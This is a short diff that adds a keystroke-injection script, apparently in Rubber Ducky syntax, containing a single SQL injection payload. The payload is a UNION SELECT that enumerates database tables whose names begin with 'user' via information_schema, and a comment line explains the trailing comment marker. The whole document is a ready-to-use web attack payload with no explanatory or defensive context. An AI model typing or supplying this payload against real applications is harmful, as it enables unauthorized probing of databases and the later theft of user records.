@@ -1,0 +1,2 @@
+REM note space after dashes "-- "
+STRING ' UNION SELECT NULL, table_name FROM information_schema.tables WHERE table_name like 'user%'-- 
